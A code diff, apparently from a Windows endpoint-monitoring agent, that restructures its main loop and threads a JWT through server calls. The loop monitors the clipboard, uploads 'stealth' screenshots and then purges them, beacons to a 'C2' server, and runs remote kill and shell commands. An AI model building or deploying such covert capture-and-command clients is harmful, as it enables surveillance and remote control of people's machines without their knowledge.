@@ -176,60 +176,63 @@ def main():
     logger.info(" INITIATING FULL COURIER-ORCHESTRATOR TEST SUITE ")
     logger.info("==================================================")
 
-    # --- Step 1: Initialize local thread-safe WAL database queue ---
-    logger.info("[*] Initializing offline transaction storage layer...")
-    local_storage.initialize_local_db()
+    clipboard_stop_event = None
+    clipboard_thread = None
 
-    # --- Step 2: Spin up the Clipboard Monitor Thread ---
-    clipboard_stop_event = threading.Event()
-    clipboard_thread = threading.Thread(
-        target=monitoring_core.monitor_clipboard,
-        args=(clipboard_callback, 1.0, clipboard_stop_event),
-        name="ClipboardMonitor",
-        daemon=True
-    )
-    clipboard_thread.start()
-    logger.info("[*] Clipboard background monitor started thread.")
-
-    # --- Step 3: Server Discovery ---
-    courier = EndpointCourier()
-    logger.info("[*] Phase 1: Cascade Server Discovery...")
-    discovered_url = resolve_admin_backend()
-
-    if not discovered_url:
-        logger.error("[!] Discovery failed. (Check server). Falling back to localhost...")
-        courier.set_base_url("http://127.0.0.1:8000")
-    else:
-        logger.info("[+] Discovery Successful: %s", discovered_url)
-        courier.set_base_url(discovered_url)
-
-    # --- Step 4: Loading or Initiating Registration Handshake ---
-    config = load_cached_config()
-    agent_id = config.get("agent_id")
-    jwt_token = config.get("jwt_token")
-
-    fingerprinter = HardwareFingerprinter()
-    tpm = TPMController()
-    shell = RemoteShell()
-
-    hostname = socket.gethostname()
     try:
-        ip_address = socket.gethostbyname(hostname)
-    except Exception:
-        ip_address = "127.0.0.1"
-    os_version = platform.platform()
-    last_known_hostname = hostname
+        # --- Step 1: Initialize local thread-safe WAL database queue ---
+        logger.info("[*] Initializing offline transaction storage layer...")
+        local_storage.initialize_local_db()
 
-    if not agent_id or not jwt_token:
-        agent_id, jwt_token = register_agent(
-            courier, fingerprinter, tpm, hostname, ip_address, os_version
+        # --- Step 2: Spin up the Clipboard Monitor Thread ---
+        clipboard_stop_event = threading.Event()
+        clipboard_thread = threading.Thread(
+            target=monitoring_core.monitor_clipboard,
+            args=(clipboard_callback, 1.0, clipboard_stop_event),
+            name="ClipboardMonitor",
+            daemon=True
         )
-    else:
-        logger.info("[+] Resumed session using cached credentials. Agent ID: %s", agent_id)
+        clipboard_thread.start()
+        logger.info("[*] Clipboard background monitor started thread.")
 
-    # --- Step 5: Main Orchestration Loop ---
-    logger.info("[*] Entering main loop execution cycle...\n")
-    try:
+        # --- Step 3: Server Discovery ---
+        courier = EndpointCourier()
+        logger.info("[*] Phase 1: Cascade Server Discovery...")
+        discovered_url = resolve_admin_backend()
+
+        if not discovered_url:
+            logger.error("[!] Discovery failed. (Check server). Falling back to localhost...")
+            courier.set_base_url("http://127.0.0.1:8000")
+        else:
+            logger.info("[+] Discovery Successful: %s", discovered_url)
+            courier.set_base_url(discovered_url)
+
+        # --- Step 4: Loading or Initiating Registration Handshake ---
+        config = load_cached_config()
+        agent_id = config.get("agent_id")
+        jwt_token = config.get("jwt_token")
+
+        fingerprinter = HardwareFingerprinter()
+        tpm = TPMController()
+        shell = RemoteShell()
+
+        hostname = socket.gethostname()
+        try:
+            ip_address = socket.gethostbyname(hostname)
+        except Exception:
+            ip_address = "127.0.0.1"
+        os_version = platform.platform()
+        last_known_hostname = hostname
+
+        if not agent_id or not jwt_token:
+            agent_id, jwt_token = register_agent(
+                courier, fingerprinter, tpm, hostname, ip_address, os_version
+            )
+        else:
+            logger.info("[+] Resumed session using cached credentials. Agent ID: %s", agent_id)
+
+        # --- Step 5: Main Orchestration Loop ---
+        logger.info("[*] Entering main loop execution cycle...\n")
         while True:
             try:
                 cycle_start = time.time()
@@ -239,7 +242,7 @@ def main():
                 
                 # 1. Process Enumeration & UI Tamper detection
                 processes = monitoring_core.get_running_processes()
-                notifier_running = any(p.get("name", "").lower() == "notifierui.exe" for p in processes)
+                notifier_running = any(p.get("name", "").lower() == "notifier_ui.exe" for p in processes)
                 
                 local_storage.enqueue_telemetry_log({
                     "event_type": "Process_Snapshot",
@@ -259,6 +262,31 @@ def main():
                         "payload": {"message": "Notifier UI process was missing and has been restarted."},
                         "timestamp": int(time.time())
                     })
+                    
+                    # Auto-Restart (Console Runner)
+                    exe_path = os.path.join(os.path.dirname(os.path.abspath(__file__)), "notifier_ui.dist", "notifier_ui.exe")
+                    py_path = os.path.join(os.path.dirname(os.path.abspath(__file__)), "notifier_ui.py")
+                    
+                    logger.info("[*] Attempting to auto-restart UI in the active user session...")
+                    if os.path.exists(exe_path):
+                        success = monitoring_core.launch_in_active_session(exe_path)
+                        if not success:
+                            # Developer Fallback: Since console_runner is run in Session 1, the breakout API will fail.
+                            import subprocess
+                            subprocess.Popen([exe_path], cwd=os.path.dirname(exe_path), creationflags=subprocess.CREATE_NEW_PROCESS_GROUP)
+                            success = True
+                    else:
+                        success = monitoring_core.launch_in_active_session(sys.executable, f'"{py_path}"')
+                        if not success:
+                            # Developer Fallback for raw .py script
+                            import subprocess
+                            subprocess.Popen([sys.executable, py_path])
+                            success = True
+                        
+                    if success:
+                        logger.info("[+] Successfully restarted notifier UI.")
+                    else:
+                        logger.error("[!] Failed to restart notifier UI.")
 
                 # 2. USB/Peripheral Drive detection
                 drives = monitoring_core.detect_current_drives()
@@ -310,7 +338,7 @@ def main():
                     file_path = screenshot_data.get("file_path")
                     if file_path and os.path.exists(file_path):
                         logger.info("[*] Uploading captured stealth screenshot: %s", file_path)
-                        upload_success = courier.upload_screenshot(agent_id, file_path)
+                        upload_success = courier.upload_screenshot(agent_id, file_path, jwt_token)
                         try:
                             os.remove(file_path)
                             logger.info("[+] OpSec: Purged local screenshot file: %s", file_path)
@@ -330,7 +358,8 @@ def main():
                         success = courier.upload_log(
                             agent_id=agent_id,
                             event_type=log["event_type"],
-                            event_data=log["event_data"]
+                            event_data=log["event_data"],
+                            token=jwt_token
                         )
                         if success:
                             successfully_sent_ids.append(log["id"])
@@ -346,10 +375,10 @@ def main():
                 logger.info("[*] Polling beacon for remote command execution...")
                 
                 # Send beacon heartbeat to backend
-                courier.send_beacon(agent_id)
+                courier.send_beacon(agent_id, jwt_token)
                 
                 # Get pending control command strings
-                commands = courier.get_pending_commands(agent_id)
+                commands = courier.get_pending_commands(agent_id, jwt_token)
                 
                 if commands:
                     logger.warning("[!] Received %d command(s) from C2 console server!", len(commands))
@@ -363,19 +392,24 @@ def main():
                             try:
                                 pid_to_kill = int(cmd_string.split(" ", 1)[1].strip())
                                 logger.warning("[!] Invoking Win32 TerminateProcess API on PID %d...", pid_to_kill)
-                                success, msg = monitoring_core.kill_process(pid_to_kill)
+                                kill_result = monitoring_core.kill_process(pid_to_kill)
+                                if isinstance(kill_result, tuple):
+                                    success, msg = kill_result
+                                else:
+                                    success = bool(kill_result)
+                                    msg = ""
                                 
                                 # Standardize outcomes into RemoteCommandResult structure
                                 result_dict = {
                                     "output": f"Win32 TerminateProcess on PID {pid_to_kill} succeeded." if success else "",
-                                    "error": "" if success else f"Win32 TerminateProcess failed. Reason: {msg}",
+                                    "error": "" if success else f"Win32 TerminateProcess failed. Reason: {msg or 'Unknown error'}",
                                     "exit_code": 0 if success else -3,
                                     "execution_time_ms": 0,
                                     "cwd": shell.current_directory,
                                     "blocked": False,
                                     "blocked_reason": None
                                 }
-                                courier.submit_command_result(cmd_id, result_dict)
+                                courier.submit_command_result(cmd_id, result_dict, jwt_token)
                                 logger.info("[+] Submitted command result: success=%s", success)
                             except (ValueError, IndexError) as err:
                                 error_msg = f"Failed to parse PID from kill command: {err}"
@@ -387,12 +421,12 @@ def main():
                                     "execution_time_ms": 0,
                                     "cwd": shell.current_directory,
                                     "blocked": False
-                                })
+                                }, jwt_token)
                         
                         # 2. Delegate to Secure Allowlisted Remote Shell
                         else:
                             result_dict = shell.execute(cmd_string)
-                            courier.submit_command_result(cmd_id, result_dict)
+                            courier.submit_command_result(cmd_id, result_dict, jwt_token)
                             logger.info("[+] Executed shell command and submitted result.")
                 else:
                     logger.info("[*] Beacon completed: no pending commands.")
@@ -423,8 +457,10 @@ def main():
 
     except KeyboardInterrupt:
         logger.info("\n[*] KeyboardInterrupt detected. Terminating suite runner safely...")
-        clipboard_stop_event.set()
-        clipboard_thread.join(timeout=2.0)
+        if clipboard_stop_event:
+            clipboard_stop_event.set()
+        if clipboard_thread and clipboard_thread.is_alive():
+            clipboard_thread.join(timeout=2.0)
         logger.info("[*] Clipboard listener stopped. Goodbye.")
 
 
